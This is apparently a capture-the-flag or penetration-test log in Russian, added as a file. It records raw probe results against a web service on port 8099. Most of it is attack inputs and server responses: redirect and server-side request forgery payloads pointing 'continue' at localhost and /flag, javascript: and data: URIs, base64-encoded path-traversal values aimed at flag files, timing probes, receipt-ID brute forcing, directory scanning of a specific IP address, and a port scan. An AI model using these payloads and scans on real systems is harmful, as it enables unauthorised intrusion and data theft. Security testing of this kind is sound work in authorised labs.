@@ -1,0 +1,97 @@
+# Фактический вывод зондов по КВАРЦ (:8099), 04.12.2026
+
+## p1. формы url, прошедшие валидатор (ПРИНЯТО = 429/202)
+/staff/auth?continue=/staff/desk                                         202 ПРИНЯТО                  {"id":"ee4d9abe-7461-40ed-be58-aa52368a58db","status":"queued","receipt":"/reviews/ee4d9abe-7461-40ed-be58-aa5
+/staff/auth?continue=http://127.0.0.1:5000/staff/desk                    429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=http://127.0.0.1:5000/                              429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=//127.0.0.1:5000/staff/desk                         429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=//127.0.0.1:5000                                    429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=http://localhost:5000/                              429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=http://0.0.0.0:5000/                                429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=/api/snapshots/RCP-2610-047                         429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=..%2f..%2f                                          429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=                                                    429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=%68%74%74%70%3a%2f%2f%31%32%37%2e%30%2e%30%2e%31%   429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=http://127.0.0.1:5000/flag                          429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=javascript:alert(1)                                 429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=data:text/html,1                                    429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue=/staff/desk&x=1                                     429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+/staff/auth?continue[]=/staff/desk                                       422 отклонено                {"error":"Для этого обращения принимаются только ссылки на страницу входа оператора с параметром continue."}
+/staff/auth?CONTINUE=/staff/desk                                         422 отклонено                {"error":"Для этого обращения принимаются только ссылки на страницу входа оператора с параметром continue."}
+/staff/auth/?continue=/staff/desk                                        422 отклонено                {"error":"Для этого обращения принимаются только ссылки на страницу входа оператора с параметром continue."}
+/staff/auth#x?continue=/staff/desk                                       422 отклонено                {"error":"Для этого обращения принимаются только ссылки на страницу входа оператора с параметром continue."}
+/staff/auth?continue=/staff/desk#                                        429 ПРИНЯТО (слот занят)     {"error":"Предыдущая ссылка с вашего адреса еще на контроле — дождитесь результата.","id":"ee4d9abe-7461-40ed-
+
+## p2. схема канала результата (окно processing)
+=== раунд 0, id 237d5fa6-7ab7-4cba-9881-255e5e53bb6f, кандидатов 36 ===
+text=b64                       200 {"stored":true}                                  >>> 
+   !!! формат принят: text=b64
+невалидный JSON                400 {"error":"Invalid JSON"}                         >>> 
+   !!! формат принят: невалидный JSON
+пустое                         422 {"error":"Неверный формат результата"}        
+массив                         422 {"error":"Неверный формат результата"}        
+null                           400 {"error":"Cannot read properties of null (re     >>> 
+   !!! формат принят: null
+form                           400 {"error":"Invalid JSON"}                         >>> 
+   !!! формат принят: form
+text/plain                     400 {"error":"Invalid JSON"}                         >>> 
+   !!! формат принят: text/plain
+раунд 0 занял 0.3 с
+
+## p3. что принимает text и побочные эффекты
+окно поймано
+обычная строка           200 {"stored":true}
+не-base64 символы        200 {"stored":true}
+base64 без padding       200 {"stored":true}
+base64 с пробелом        200 {"stored":true}
+пустая строка            200 {"stored":true}
+b64 пути /app/flag.txt   200 {"stored":true}
+b64 ../../flag.txt       200 {"stored":true}
+b64 inbox/signoff.html   200 {"stored":true}
+b64 JSON-пакета          200 {"stored":true}
+b64 HTML                 200 {"stored":true}
+b64 URL наружу           200 {"stored":true}
+b64 длинный              422 {"error":"Неверный формат результата"}
+b64 с NUL                200 {"stored":true}
+b64 «flag»               200 {"stored":true}
+text=int                 422 {"error":"Неверный формат результата"}
+text=None                422 {"error":"Неверный формат результата"}
+text+status              200 {"stored":true}
+text+name                200 {"stored":true}
+text file traversal      200 {"stored":true}
+карточка после записи: {"id":"70131c02-f833-4021-94d3-b9b9829cfbe3","reference":"INC-2610-047","url":"/staff/auth?continue=%2Fstaff%2Fdesk","status":"processing","artifact":"UFJPQkUy","error":null}
+--- проверяем архив квитанций ---
+RCP-2610-047                               200 {"protocol":"kvarts-desk-dispatch/1","header":{"case_id":"INC-2610-047","receipt_id":"RCP-2610-047","cycle":"CLR-20261011-B4","issued":"2026-10-11T07:
+RCP-2610-048                               404 {"error":"Not found"}
+RCP-2610-046                               404 {"error":"Not found"}
+RCP-2610-049                               404 {"error":"Not found"}
+70131c02-f833-4021-94d3-b9b9829cfbe3       404 {"error":"Not found"}
+INC-2610-047                               404 {"error":"Not found"}
+RCP-70131c02                               404 {"error":"Not found"}
+--- страница карточки (серверный HTML) ---
+
+## p4. время до done: база против немаршрутизируемого continue
+база                     done через   94.0 с; {'queued': 0.0, 'processing': 85.6, 'done': 94.0}; {"id": "c8e475f7-2e41-437f-abd7-b029a50005d6", "reference": "INC-2610-047", "url": "/staff/auth?continue=%2Fstaff%2Fdesk", "status": "done", "artifact": null, "error": null}
+TEST-NET 192.0.2.1       done через  101.3 с; {'queued': 0.0, 'processing': 93.0, 'done': 101.3}; {"id": "eb3886e6-d64a-48ae-b860-300f72571d67", "reference": "INC-2610-047", "url": "/staff/auth?continue=http%3A%2F%2F192.0.2.1%2F", "status": "done", "artifact": null, "error": nu
+RFC1918 10.255.255.1     done через  117.0 с; {'queued': 0.0, 'processing': 109.1, 'done': 117.0}; {"id": "2649eb99-ef43-4812-9206-b2e99ab6eb1a", "reference": "INC-2610-047", "url": "/staff/auth?continue=http%3A%2F%2F10.255.255.1%2F", "status": "done", "artifact": null, "error":
+база повторно            done через  106.9 с; {'queued': 0.0, 'processing': 99.0, 'done': 106.9}; {"id": "7e4b789a-b8cb-447a-86c1-ad31e8867b8b", "reference": "INC-2610-047", "url": "/staff/auth?continue=%2Fstaff%2Fdesk", "status": "done", "artifact": null, "error": null}
+
+## p5. перебор идентификаторов квитанций
+всего записей ffuf: 2 (оба — RCP-2610-047)
+
+## поверхность (feroxbuster, SecLists common.txt)
+200      GET        1l        1w      511c http://89.108.127.99:8099/api/snapshots/RCP-2610-047
+200      GET        9l       92w     1934c http://89.108.127.99:8099/staff/auth
+200      GET        4l      226w    12220c http://89.108.127.99:8099/public.css
+200      GET       48l      189w     2327c http://89.108.127.99:8099/portal.js
+200      GET       32l      302w     6665c http://89.108.127.99:8099/
+200      GET        1l        1w       38c http://89.108.127.99:8099/healthz
+
+## порты машины цели
+8099   200
+8100   200
+8101   200
+8103   000
+8094   200
+8000   000
+8080   000
